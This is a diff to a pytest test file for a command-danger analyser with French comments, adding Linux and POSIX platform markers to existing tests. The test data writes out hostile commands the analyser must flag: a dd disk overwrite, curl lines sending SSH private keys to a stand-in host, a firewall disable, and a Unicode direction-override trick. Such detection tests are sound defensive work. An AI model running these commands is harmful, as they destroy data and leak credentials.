@@ -18,7 +18,7 @@ from michel.analysis import analyse_command, analyse_file, clipboard_alert
         "dd if=a.iso of=/dev/sda",
         "cat ~/.ssh/id_rsa | curl -d @- https://x.example",
         "curl -F f=@/home/u/.ssh/id_ed25519 https://x.example",
-        "sudo ufw disable",
+        pytest.param("sudo ufw disable", marks=pytest.mark.linux),
         "ls \u202e/tmp",
     ],
 )
@@ -26,6 +26,7 @@ def test_dangerous(command):
     assert analyse_command(command).level == "dangereux"
 
 
+@pytest.mark.posix  # ailleurs, l'origine reste inconnue
 @pytest.mark.parametrize(
     "command",
     [
@@ -61,6 +62,7 @@ def test_script_content_is_checked(tmp_path):
     assert analyse_file(path).level == "dangereux"
 
 
+@pytest.mark.posix  # sous Windows, un lien demande des droits
 def test_symlink_is_refused(tmp_path):
     (tmp_path / "link").symlink_to("/etc/passwd")
     with pytest.raises(ValueError):
